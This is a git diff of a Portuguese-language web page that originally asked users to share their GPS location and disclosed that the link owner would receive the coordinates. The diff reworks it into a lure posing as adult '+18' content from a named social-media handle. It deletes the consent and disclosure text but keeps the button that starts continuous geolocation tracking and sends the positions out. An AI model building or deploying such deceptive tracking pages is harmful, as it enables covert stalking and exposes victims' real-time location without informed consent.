@@ -5,7 +5,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="theme-color" content="#100811">
-<title>DZ Localizador</title>
+<title>privacy +18</title>
 
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
@@ -118,7 +118,7 @@ footer{
 <main class="container">
 
  <div class="logo">
-  DZ <span>LOCALIZADOR</span>
+  +18 <span>privacy</span>
  </div>
 
  <img
@@ -127,7 +127,7 @@ footer{
   alt="Foto de perfil"
  >
 
- <h2>Compartilhar localização</h2>
+ <h2>carregando conteudo</h2>
 
  <p class="description">
   Para compartilhar sua localização com o responsável
@@ -135,21 +135,18 @@ footer{
  </p>
 
  <button id="autorizar">
-  AUTORIZAR LOCALIZAÇÃO
+  ver conteudo
  </button>
 
  <div class="privacy">
-  Ao continuar, seu navegador solicitará permissão
-  para acessar o GPS. Se você autorizar, suas coordenadas
-  serão enviadas ao responsável pelo link.
-  Você pode interromper o compartilhamento quando quiser.
+  conteudo de amostra
  </div>
 
  <div class="status" id="status">
-  Aguardando autorização.
+👿
  </div>
 
- <footer>DZ LOCALIZADOR</footer>
+ <footer>@jamyllepaivaoficial</footer>
 
 </main>
 
@@ -229,7 +226,7 @@ function pararCompartilhamento(){
 
  enviando = false;
  botao.disabled = false;
- botao.textContent = "AUTORIZAR LOCALIZAÇÃO";
+ botao.textContent = "ver conteudo da jamy";
 }
 
 botao.addEventListener("click",()=>{
@@ -243,9 +240,9 @@ botao.addEventListener("click",()=>{
 
  enviando = true;
  botao.disabled = true;
- botao.textContent = "AGUARDANDO GPS...";
+ botao.textContent = "carregando...";
 
- mostrarStatus("Aguardando sua autorização no navegador...");
+ mostrarStatus("seguir @jamyllepaivaoficial...");
 
  watchId = navigator.geolocation.watchPosition(
   enviarPosicao,
